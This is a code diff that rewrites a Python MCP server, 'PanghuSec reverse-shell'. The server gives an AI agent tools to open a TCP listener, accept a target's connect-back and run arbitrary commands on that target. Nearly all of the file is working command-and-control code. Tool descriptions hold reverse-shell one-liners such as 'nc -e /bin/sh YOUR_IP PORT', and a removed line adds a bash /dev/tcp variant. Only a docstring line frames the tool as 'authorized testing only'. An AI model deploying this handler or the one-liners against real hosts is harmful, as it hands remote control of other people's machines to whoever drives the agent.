@@ -1,328 +1,407 @@
 #!/usr/bin/env python3
-"""
-Reverse Shell MCP Server - 反向 Shell MCP 服务
+"""PanghuSec reverse-shell MCP server.
 
-通过 MCP 协议暴露反向 Shell 能力：开启/停止监听、与已连接客户端交互执行命令。
-无需修改 PanghuSec 后端，在「设置 → 外部 MCP」中以 stdio 方式添加即可。
+A single-file, standard-library-only MCP server speaking JSON-RPC 2.0 over
+stdio (newline-delimited). It owns one TCP listener and at most one connected
+client session: an operator starts the listener, an authorized test target
+connects back, and commands are exchanged over that socket.
 
-依赖：pip install mcp（或使用项目 venv）
-运行：python mcp_reverse_shell.py  或  python3 mcp_reverse_shell.py
+Run it directly or let an MCP client spawn it, e.g.::
+
+    python3 mcp_reverse_shell.py
+
+Authorized testing only: the listener binds 0.0.0.0, so keep the port behind
+a firewall or on an isolated lab network.
 """
 
 from __future__ import annotations
 
-import asyncio
+import json
 import socket
+import sys
 import threading
-import time
-from typing import Any
+import uuid
+from typing import Any, Callable
 
-from mcp.server.fastmcp import FastMCP
-
-# ---------------------------------------------------------------------------
-# 反向 Shell 状态（单例：一个监听器、一个已连接客户端）
-# ---------------------------------------------------------------------------
-
-_LISTENER: socket.socket | None = None
-_LISTENER_THREAD: threading.Thread | None = None
-_LISTENER_PORT: int | None = None
-_CLIENT_SOCK: socket.socket | None = None
-_CLIENT_ADDR: tuple[str, int] | None = None
-_LOCK = threading.Lock()
-_STOP_EVENT = threading.Event()
-_READY_EVENT = threading.Event()
-_LAST_LISTEN_ERROR: str | None = None
-_LISTENER_THREAD_JOIN_TIMEOUT = 1.0
-_START_READY_TIMEOUT = 1.5
-
-# 用于 send_command 的输出结束标记（避免无限等待）
-_END_MARKER = "__RS_DONE__"
-_RECV_TIMEOUT = 30.0
-_RECV_CHUNK = 4096
+SERVER_NAME = "reverse-shell"
+SERVER_VERSION = "1.0.0"
+DEFAULT_PROTOCOL_VERSION = "2024-11-05"
+RECV_CHUNK_BYTES = 4096
+COMMAND_TIMEOUT_SECONDS = 30.0
+ACCEPT_POLL_SECONDS = 0.5
 
 
-def _get_local_ips() -> list[str]:
-    """获取本机 IP 列表（供目标机反弹连接用），优先非 127 地址。"""
-    ips: list[str] = []
+# --------------------------------------------------------------------------
+# Listener / session state
+# --------------------------------------------------------------------------
+
+def _local_addresses() -> list[str]:
+    """Best-effort list of local IPv4 addresses a target could connect to."""
+    addresses: list[str] = []
+    probe = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        s.connect(("8.8.8.8", 80))
-        ip = s.getsockname()[0]
-        s.close()
-        if ip and ip != "127.0.0.1":
-            ips.append(ip)
+        # UDP "connect" only selects a route; nothing is transmitted.
+        probe.connect(("8.8.8.8", 80))
+        candidate = probe.getsockname()[0]
+        if candidate and candidate != "127.0.0.1":
+            addresses.append(candidate)
     except OSError:
         pass
-    if not ips:
+    finally:
+        probe.close()
+    if not addresses:
         try:
-            ip = socket.gethostbyname(socket.gethostname())
-            if ip:
-                ips.append(ip)
+            addresses.append(socket.gethostbyname(socket.gethostname()))
+        except OSError:
+            addresses.append("127.0.0.1")
+    return addresses
+
+
+class ReverseShellSession:
+    """One listener plus at most one client, guarded by locks.
+
+    The accept thread never accepts a second client while one is attached;
+    extra connections wait in the listen backlog and are picked up after a
+    disconnect. Stopping closes both sockets, which also unblocks any
+    command currently waiting for output.
+    """
+
+    def __init__(self) -> None:
+        self._lock = threading.Lock()
+        self._command_lock = threading.Lock()
+        self._stop = threading.Event()
+        self._listener: socket.socket | None = None
+        self._client: socket.socket | None = None
+        self._client_address: tuple[str, int] | None = None
+        self._port: int | None = None
+        self._accept_thread: threading.Thread | None = None
+
+    # -- lifecycle ---------------------------------------------------------
+
+    def start(self, port: int) -> str:
+        with self._lock:
+            if self._listener is not None:
+                return (
+                    f"已在监听中（端口: {self._port}），"
+                    "请先调用 reverse_shell_stop_listener 再重新启动。"
+                )
+            listener = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+            try:
+                listener.bind(("0.0.0.0", port))
+                listener.listen(5)
+            except OSError as exc:
+                listener.close()
+                return f"启动监听失败（0.0.0.0:{port}）：{exc}"
+            listener.settimeout(ACCEPT_POLL_SECONDS)
+            self._stop.clear()
+            self._listener = listener
+            self._port = port
+            self._accept_thread = threading.Thread(
+                target=self._accept_loop, name="reverse-shell-accept", daemon=True
+            )
+            self._accept_thread.start()
+        targets = ", ".join(f"{ip}:{port}" for ip in _local_addresses())
+        return (
+            f"已在 0.0.0.0:{port} 开始监听。目标机请反弹到: {targets}"
+            "（任选其一）。连接后使用 reverse_shell_send_command 执行命令。"
+        )
+
+    def stop(self) -> str:
+        with self._lock:
+            self._stop.set()
+            listener, client = self._listener, self._client
+            thread = self._accept_thread
+            self._listener = self._client = None
+            self._client_address = None
+            self._port = None
+            self._accept_thread = None
+        for sock in (client, listener):
+            if sock is not None:
+                try:
+                    sock.close()
+                except OSError:
+                    pass
+        if thread is not None and thread is not threading.current_thread():
+            thread.join(timeout=2.0)
+        return "监听已停止，已断开当前客户端（如有）。"
+
+    def disconnect(self) -> str:
+        with self._lock:
+            client, address = self._client, self._client_address
+            self._client = None
+            self._client_address = None
+        if client is None:
+            return "当前无已连接客户端。"
+        try:
+            client.close()
         except OSError:
             pass
-    if not ips:
-        ips.append("127.0.0.1")
-    return ips
+        return f"已断开客户端 {address[0]}:{address[1]}，监听继续等待新连接。"
 
+    def status_text(self) -> str:
+        with self._lock:
+            listening = self._listener is not None
+            port = self._port
+            address = self._client_address
+            connected = self._client is not None
+        connect_back = (
+            ", ".join(f"{ip}:{port}" for ip in _local_addresses())
+            if listening and port is not None
+            else "-"
+        )
+        return "\n".join(
+            [
+                f"监听中: {listening}",
+                f"端口: {port}",
+                f"反弹地址(目标机连接): {connect_back}",
+                f"已连接: {connected}",
+                f"客户端: {f'{address[0]}:{address[1]}' if address else '-'}",
+            ]
+        )
 
-def _accept_loop(port: int) -> None:
-    """在后台线程中：bind、listen、accept，只接受一个客户端。"""
-    global _LISTENER, _CLIENT_SOCK, _CLIENT_ADDR, _LISTENER_PORT, _LAST_LISTEN_ERROR
-    sock: socket.socket | None = None
-    try:
-        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-        sock.bind(("0.0.0.0", port))
-        sock.listen(1)
-        # 避免 stop_listener 关闭后 accept() 长时间不返回：用超时轮询检查停止事件
-        sock.settimeout(0.5)
-        with _LOCK:
-            _LISTENER = sock
-            _LISTENER_PORT = port
-            _LAST_LISTEN_ERROR = None
-            _READY_EVENT.set()
-        # 循环 accept：只接受一个连接，或等待 stop 事件
-        while not _STOP_EVENT.is_set():
+    # -- command channel ---------------------------------------------------
+
+    def send_command(self, command: str) -> str:
+        with self._command_lock:
+            with self._lock:
+                client = self._client
+            if client is None:
+                return (
+                    "错误：当前无已连接客户端。请先 start_listener，"
+                    "等待目标连接后再 send_command。"
+                )
+            # Unique end-of-output sentinel. The quoted split keeps the full
+            # sentinel out of any echoed input line, so only the shell's own
+            # echo output can terminate the read.
+            token = uuid.uuid4().hex
+            sentinel = f"__PANGHU_DONE_{token}__"
+            payload = f"{command.strip()}\necho __PANGHU_DONE_'{token}'__\n"
             try:
-                client, addr = sock.accept()
+                client.settimeout(COMMAND_TIMEOUT_SECONDS)
+                client.sendall(payload.encode("utf-8", errors="replace"))
+                buffer = b""
+                while sentinel.encode() not in buffer:
+                    try:
+                        chunk = client.recv(RECV_CHUNK_BYTES)
+                    except socket.timeout:
+                        break
+                    if not chunk:
+                        break
+                    buffer += chunk
+            except OSError as exc:
+                self._drop_client(client)
+                return f"连接已断开: {exc}"
+            text = buffer.decode("utf-8", errors="replace")
+            if sentinel in text:
+                text = text.split(sentinel, 1)[0]
+            return text.strip() or "(无输出)"
+
+    def _drop_client(self, client: socket.socket) -> None:
+        with self._lock:
+            if self._client is client:
+                self._client = None
+                self._client_address = None
+        try:
+            client.close()
+        except OSError:
+            pass
+
+    def _accept_loop(self) -> None:
+        while not self._stop.is_set():
+            with self._lock:
+                listener = self._listener
+                occupied = self._client is not None
+            if listener is None:
+                return
+            if occupied:
+                # Leave further connections queued in the backlog.
+                self._stop.wait(0.2)
+                continue
+            try:
+                client, address = listener.accept()
             except socket.timeout:
                 continue
             except OSError:
-                break
-            with _LOCK:
-                _CLIENT_SOCK = client
-                _CLIENT_ADDR = (addr[0], addr[1])
-            break
-    except OSError as e:
-        with _LOCK:
-            _LAST_LISTEN_ERROR = str(e)
-            _READY_EVENT.set()
-    finally:
-        with _LOCK:
-            _LISTENER = None
-            _LISTENER_PORT = None
-        if sock is not None:
+                return
+            with self._lock:
+                if self._stop.is_set() or self._listener is not listener:
+                    client.close()
+                    return
+                self._client = client
+                self._client_address = (address[0], address[1])
+
+
+SESSION = ReverseShellSession()
+
+
+# --------------------------------------------------------------------------
+# Tool surface (names and parameters are the public contract)
+# --------------------------------------------------------------------------
+
+def _tool_start_listener(args: dict[str, Any]) -> str:
+    port = args.get("port")
+    if isinstance(port, bool) or not isinstance(port, int) or not 1 <= port <= 65535:
+        return "端口需为 1–65535 之间的整数。"
+    return SESSION.start(port)
+
+
+def _tool_send_command(args: dict[str, Any]) -> str:
+    command = args.get("command")
+    if not isinstance(command, str) or not command.strip():
+        return "command 需为非空字符串。"
+    return SESSION.send_command(command)
+
+
+TOOLS: list[dict[str, Any]] = [
+    {
+        "name": "reverse_shell_start_listener",
+        "description": (
+            "在指定端口启动反向 Shell 监听，等待授权测试目标反向连接"
+            "（如 nc -e /bin/sh YOUR_IP PORT）。同一时间仅一个监听器与一个客户端。"
+        ),
+        "inputSchema": {
+            "type": "object",
+            "properties": {"port": {"type": "integer", "description": "监听端口 1–65535"}},
+            "required": ["port"],
+        },
+        "handler": _tool_start_listener,
+    },
+    {
+        "name": "reverse_shell_stop_listener",
+        "description": "停止反向 Shell 监听并断开当前客户端。",
+        "inputSchema": {"type": "object", "properties": {}},
+        "handler": lambda args: SESSION.stop(),
+    },
+    {
+        "name": "reverse_shell_status",
+        "description": "查看状态：是否监听、端口、反弹地址、是否已连接及客户端地址。",
+        "inputSchema": {"type": "object", "properties": {}},
+        "handler": lambda args: SESSION.status_text(),
+    },
+    {
+        "name": "reverse_shell_send_command",
+        "description": "向已连接的反向 Shell 客户端发送一条命令并返回输出。",
+        "inputSchema": {
+            "type": "object",
+            "properties": {"command": {"type": "string", "description": "要执行的命令"}},
+            "required": ["command"],
+        },
+        "handler": _tool_send_command,
+    },
+    {
+        "name": "reverse_shell_disconnect",
+        "description": "仅断开当前客户端，监听保持运行并继续等待新连接。",
+        "inputSchema": {"type": "object", "properties": {}},
+        "handler": lambda args: SESSION.disconnect(),
+    },
+]
+
+
+# --------------------------------------------------------------------------
+# Minimal MCP stdio transport (JSON-RPC 2.0, one message per line)
+# --------------------------------------------------------------------------
+
+class StdioMcpServer:
+    """Dispatches initialize / ping / tools/list / tools/call.
+
+    Each request runs on its own thread so a long-running tool call does not
+    block status or stop requests; replies are serialized with a write lock
+    and carry the originating request id.
+    """
+
+    def __init__(self, name: str, version: str, instructions: str, tools: list[dict[str, Any]]):
+        self._name = name
+        self._version = version
+        self._instructions = instructions
+        self._tools = {tool["name"]: tool for tool in tools}
+        self._write_lock = threading.Lock()
+
+    def serve(self) -> None:
+        for line in sys.stdin:
+            line = line.strip()
+            if not line:
+                continue
             try:
-                sock.close()
-            except OSError:
-                pass
+                message = json.loads(line)
+            except json.JSONDecodeError:
+                self._reply_error(None, -32700, "Parse error")
+                continue
+            if not isinstance(message, dict):
+                self._reply_error(None, -32600, "Invalid Request")
+                continue
+            if "id" not in message:  # notification: never answered
+                continue
+            threading.Thread(target=self._dispatch, args=(message,), daemon=True).start()
 
+    def _dispatch(self, message: dict[str, Any]) -> None:
+        request_id = message.get("id")
+        method = message.get("method")
+        params = message.get("params") or {}
+        if not isinstance(params, dict):
+            self._reply_error(request_id, -32602, "Invalid params")
+            return
+        if method == "initialize":
+            requested = params.get("protocolVersion")
+            self._reply(request_id, {
+                "protocolVersion": requested if isinstance(requested, str) else DEFAULT_PROTOCOL_VERSION,
+                "capabilities": {"tools": {"listChanged": False}},
+                "serverInfo": {"name": self._name, "version": self._version},
+                "instructions": self._instructions,
+            })
+        elif method == "ping":
+            self._reply(request_id, {})
+        elif method == "tools/list":
+            self._reply(request_id, {"tools": [
+                {key: tool[key] for key in ("name", "description", "inputSchema")}
+                for tool in self._tools.values()
+            ]})
+        elif method == "tools/call":
+            self._call_tool(request_id, params)
+        else:
+            self._reply_error(request_id, -32601, f"Method not found: {method}")
 
-def _start_listener(port: int) -> str:
-    global _LISTENER_THREAD, _LISTENER_PORT, _CLIENT_SOCK, _CLIENT_ADDR, _LAST_LISTEN_ERROR
-    old_thread: threading.Thread | None = None
-    with _LOCK:
-        if _LISTENER is not None:
-            # _LISTENER_PORT 可能短暂为 None（例如刚 stop/start），因此做个兜底显示
-            show_port = _LISTENER_PORT if _LISTENER_PORT is not None else port
-            return f"已在监听中（端口: {show_port}），请先 stop_listener 再重新 start。"
-        if _CLIENT_SOCK is not None:
-            try:
-                _CLIENT_SOCK.close()
-            except OSError:
-                pass
-            _CLIENT_SOCK = None
-            _CLIENT_ADDR = None
-        old_thread = _LISTENER_THREAD
-
-    # 若旧线程还没完全退出，短暂等待一下以减少端口绑定失败概率
-    if old_thread is not None and old_thread.is_alive():
-        old_thread.join(timeout=0.5)
-
-    _STOP_EVENT.clear()
-    _READY_EVENT.clear()
-    _LAST_LISTEN_ERROR = None
-    th = threading.Thread(target=_accept_loop, args=(port,), daemon=True)
-    th.start()
-    _LISTENER_THREAD = th
-
-    # 等待后台线程完成 bind/listen（或失败）
-    _READY_EVENT.wait(timeout=_START_READY_TIMEOUT)
-    with _LOCK:
-        err = _LAST_LISTEN_ERROR
-        listening = _LISTENER is not None
-
-    if listening:
-        ips = _get_local_ips()
-        addrs = ", ".join(f"{ip}:{port}" for ip in ips)
-        return (
-            f"已在 0.0.0.0:{port} 开始监听。"
-            f"目标机请反弹到: {addrs}（任选其一）。连接后使用 reverse_shell_send_command 执行命令。"
-        )
-
-    if err:
-        return f"启动监听失败（0.0.0.0:{port}）：{err}"
-
-    # 仍未准备好：可能线程调度较慢或环境异常；给出可操作的提示
-    return f"启动监听未确认成功（0.0.0.0:{port}）。请调用 reverse_shell_status 确认，或稍后重试。"
-
-
-def _stop_listener() -> str:
-    global _LISTENER, _LISTENER_THREAD, _CLIENT_SOCK, _CLIENT_ADDR, _LISTENER_PORT
-    listener_sock: socket.socket | None = None
-    client_sock: socket.socket | None = None
-    old_thread: threading.Thread | None = None
-    with _LOCK:
-        _STOP_EVENT.set()
-        _READY_EVENT.set()
-        listener_sock = _LISTENER
-        old_thread = _LISTENER_THREAD
-        _LISTENER = None
-        _LISTENER_PORT = None
-        client_sock = _CLIENT_SOCK
-        _CLIENT_SOCK = None
-        _CLIENT_ADDR = None
-
-    if listener_sock is not None:
+    def _call_tool(self, request_id: Any, params: dict[str, Any]) -> None:
+        tool = self._tools.get(params.get("name"))
+        if tool is None:
+            self._reply_error(request_id, -32602, f"Unknown tool: {params.get('name')}")
+            return
+        arguments = params.get("arguments") or {}
+        if not isinstance(arguments, dict):
+            self._reply_error(request_id, -32602, "arguments must be an object")
+            return
+        handler: Callable[[dict[str, Any]], str] = tool["handler"]
         try:
-            listener_sock.close()
-        except OSError:
-            pass
-    if client_sock is not None:
-        try:
-            client_sock.close()
-        except OSError:
-            pass
+            text = handler(arguments)
+            is_error = False
+        except Exception as exc:  # surfaced to the client, never to stdout raw
+            text, is_error = f"工具执行异常: {exc}", True
+        self._reply(request_id, {
+            "content": [{"type": "text", "text": text}],
+            "isError": is_error,
+        })
 
-    # 等待监听线程退出，避免 stop/start 竞态导致“端口 None 仍提示已在监听中”
-    if old_thread is not None and old_thread.is_alive():
-        old_thread.join(timeout=_LISTENER_THREAD_JOIN_TIMEOUT)
-    with _LOCK:
-        _LISTENER_THREAD = None
-    return "监听已停止，已断开当前客户端（如有）。"
+    def _reply(self, request_id: Any, result: dict[str, Any]) -> None:
+        self._write({"jsonrpc": "2.0", "id": request_id, "result": result})
 
+    def _reply_error(self, request_id: Any, code: int, message: str) -> None:
+        self._write({"jsonrpc": "2.0", "id": request_id,
+                     "error": {"code": code, "message": message}})
 
-def _disconnect_client() -> str:
-    global _CLIENT_SOCK, _CLIENT_ADDR
-    with _LOCK:
-        if _CLIENT_SOCK is None:
-            return "当前无已连接客户端。"
-        try:
-            _CLIENT_SOCK.close()
-        except OSError:
-            pass
-        addr = _CLIENT_ADDR
-        _CLIENT_SOCK = None
-        _CLIENT_ADDR = None
-    return f"已断开客户端 {addr}。"
+    def _write(self, payload: dict[str, Any]) -> None:
+        with self._write_lock:
+            sys.stdout.write(json.dumps(payload, ensure_ascii=False) + "\n")
+            sys.stdout.flush()
 
 
-def _status() -> dict[str, Any]:
-    with _LOCK:
-        listening = _LISTENER is not None
-        port = _LISTENER_PORT
-        connected = _CLIENT_SOCK is not None
-        addr = _CLIENT_ADDR
-    connect_back = None
-    if listening and port is not None:
-        ips = _get_local_ips()
-        connect_back = [f"{ip}:{port}" for ip in ips]
-    return {
-        "listening": listening,
-        "port": port,
-        "connect_back": connect_back,
-        "connected": connected,
-        "client_address": f"{addr[0]}:{addr[1]}" if addr else None,
-    }
-
-
-def _send_command_blocking(command: str, timeout: float = _RECV_TIMEOUT) -> str:
-    """在同步上下文中向已连接客户端发送命令并读取输出（带结束标记）。"""
-    global _CLIENT_SOCK, _CLIENT_ADDR
-    with _LOCK:
-        client = _CLIENT_SOCK
-    if client is None:
-        return "错误：当前无已连接客户端。请先 start_listener，等待目标连接后再 send_command。"
-    # 使用结束标记以便可靠地截断输出
-    wrapped = f"{command.strip()}\necho {_END_MARKER}\n"
-    try:
-        client.settimeout(timeout)
-        client.sendall(wrapped.encode("utf-8", errors="replace"))
-        data = b""
-        while True:
-            try:
-                chunk = client.recv(_RECV_CHUNK)
-                if not chunk:
-                    break
-                data += chunk
-                if _END_MARKER.encode() in data:
-                    break
-            except socket.timeout:
-                break
-        text = data.decode("utf-8", errors="replace")
-        if _END_MARKER in text:
-            text = text.split(_END_MARKER)[0].strip()
-        return text or "(无输出)"
-    except (ConnectionResetError, BrokenPipeError, OSError) as e:
-        with _LOCK:
-            if _CLIENT_SOCK is client:
-                _CLIENT_SOCK = None
-                _CLIENT_ADDR = None
-        return f"连接已断开: {e}"
-    except Exception as e:
-        return f"执行异常: {e}"
-
-
-# ---------------------------------------------------------------------------
-# MCP 服务与工具
-# ---------------------------------------------------------------------------
-
-app = FastMCP(
-    name="reverse-shell",
-    instructions="反向 Shell MCP：在本地开启 TCP 监听，等待目标机连接后通过工具执行命令。",
-)
-
-
-@app.tool(
-    description="在指定端口启动反向 Shell 监听。目标机需执行反向连接（如 nc -e /bin/sh YOUR_IP PORT 或 bash -i >& /dev/tcp/YOUR_IP/PORT 0>&1）。仅支持一个监听器与一个客户端。",
-)
-def reverse_shell_start_listener(port: int) -> str:
-    """Start reverse shell listener on the given port (e.g. 4444)."""
-    if port < 1 or port > 65535:
-        return "端口需在 1–65535 之间。"
-    return _start_listener(port)
-
-
-@app.tool(
-    description="停止反向 Shell 监听并断开当前客户端。",
-)
-def reverse_shell_stop_listener() -> str:
-    """Stop the listener and disconnect the current client."""
-    return _stop_listener()
-
-
-@app.tool(
-    description="查看当前状态：是否在监听、端口、是否有客户端连接及客户端地址。",
-)
-def reverse_shell_status() -> str:
-    """Get listener and client connection status."""
-    s = _status()
-    lines = [
-        f"监听中: {s['listening']}",
-        f"端口: {s['port']}",
-        f"反弹地址(目标机连接): {', '.join(s['connect_back']) if s.get('connect_back') else '-'}",
-        f"已连接: {s['connected']}",
-        f"客户端: {s['client_address'] or '-'}",
-    ]
-    return "\n".join(lines)
-
-
-@app.tool(
-    description="向已连接的反向 Shell 客户端发送一条命令并返回输出。若无连接请先 start_listener 并等待目标连接。",
-)
-async def reverse_shell_send_command(command: str) -> str:
-    """Send a command to the connected reverse shell client and return output."""
-    # 在线程池中执行阻塞的 socket I/O，避免长时间占用 MCP 主线程，使 status/stop_listener 等仍可响应
-    return await asyncio.to_thread(_send_command_blocking, command)
-
-
-@app.tool(
-    description="仅断开当前客户端连接，不停止监听（可继续等待新连接）。",
-)
-def reverse_shell_disconnect() -> str:
-    """Disconnect the current client without stopping the listener."""
-    return _disconnect_client()
+def main() -> None:
+    StdioMcpServer(
+        name=SERVER_NAME,
+        version=SERVER_VERSION,
+        instructions="反向 Shell MCP：开启本地 TCP 监听，授权目标连接后通过工具执行命令。",
+        tools=TOOLS,
+    ).serve()
 
 
 if __name__ == "__main__":
-    app.run(transport="stdio")
+    main()
